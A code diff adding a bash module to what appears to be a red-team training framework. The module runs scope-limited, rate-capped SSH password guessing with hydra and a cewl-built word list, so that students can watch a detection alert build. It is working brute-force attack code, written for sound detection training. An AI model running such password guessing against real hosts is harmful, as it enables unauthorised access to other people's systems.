@@ -1,0 +1,56 @@
+# summary: SSH password-guessing against one scoped host, slow enough to watch (the detection lesson)
+# runs-on: redteam
+# labs: cyb-p02 cyb-p10 net-p03
+# A red-team play: it guesses SSH passwords against ONE host in the loaded
+# scope, slowly, so analysts can watch the alert build. It wraps hydra with a
+# word list built on the spot from a lab web page (cewl) or a list you give.
+# The made-up accounts and their passwords are keys: they live in the private
+# instructor data, not here.
+#   sudo vela-play guess-ssh --start --target 10.44.0.61 --user staff --from-page http://10.44.0.70/team
+#   sudo vela-play guess-ssh --start --target 10.44.0.62 --users data/users-cyb-p10.txt --list data/pw-cyb-p10.txt
+#   sudo vela-play guess-ssh --stop
+#   vela-play guess-ssh --status
+# Options:
+#   --target A       the one host to try (required; must be in the scope)
+#   --user U         a single username, or --users FILE (one per line)
+#   --from-page URL  build the password list from this scoped page (cewl)
+#   --list FILE      use this password list instead (from the pack's data/)
+#   --rate N         guesses in parallel (default 4, kept low on purpose)
+# hydra stops at the first that works; nothing is changed on the target.
+!
+_tgt() { [[ -n "$1" ]] || die "give --target (one host in the scope)."; target "$1"; }
+
+play_start() {
+  need_tool hydra
+  local tgt="" user="" users="" page="" list="" rate=4
+  while [[ $# -gt 0 ]]; do case "$1" in
+    --target) tgt="$2"; shift 2 ;; --user) user="$2"; shift 2 ;; --users) users="$2"; shift 2 ;;
+    --from-page) page="$2"; shift 2 ;; --list) list="$2"; shift 2 ;; --rate) rate="$2"; shift 2 ;;
+    *) die "guess-ssh: unknown option $1" ;; esac; done
+  _tgt "$tgt"
+  [[ "$rate" =~ ^[0-9]+$ ]] && (( rate >= 1 && rate <= 16 )) || die "--rate is 1 to 16 (kept low so the attack is watchable)."
+  [[ -n "$user" || -n "$users" ]] || die "give --user U or --users FILE (the made-up lab accounts; they come with the pack)."
+  # Build or find the password list.
+  local pw="$STATE_DIR/words.txt"
+  if [[ -n "$list" ]]; then
+    [[ -r "$list" ]] || die "no password list at $list (it ships in the pack's data/)."
+    cp "$list" "$pw"
+  elif [[ -n "$page" ]]; then
+    need_tool cewl
+    # The page it reads must be in the scope too.
+    local host; host=$(sed -E 's#https?://([^/:]+).*#\1#' <<<"$page"); target "$host"
+    cewl -d 1 -m 4 -w "$pw" "$page" >/dev/null 2>&1 || die "cewl could not read $page."
+    ok "Built a $(wc -l <"$pw")-word list from $page"
+  else
+    die "give --from-page URL (build a list) or --list FILE."
+  fi
+  local uarg; [[ -n "$users" ]] && { [[ -r "$users" ]] || die "no user list $users"; uarg=(-L "$users"); } || uarg=(-l "$user")
+  bg_start guess hydra -t "$rate" -W 1 -f "${uarg[@]}" -P "$pw" -o "$STATE_DIR/hits.txt" "ssh://$tgt"
+  say "  guessing ssh on $tgt at ~$rate parallel; watch Vela for the SSH login-guessing alert"
+}
+
+play_stop() { bg_stop guess; }
+play_status() {
+  bg_status guess
+  [[ -s "$STATE_DIR/hits.txt" ]] && { say "  found (for the answer key, kept private):"; sed 's/^/    /' "$STATE_DIR/hits.txt"; } || true
+}
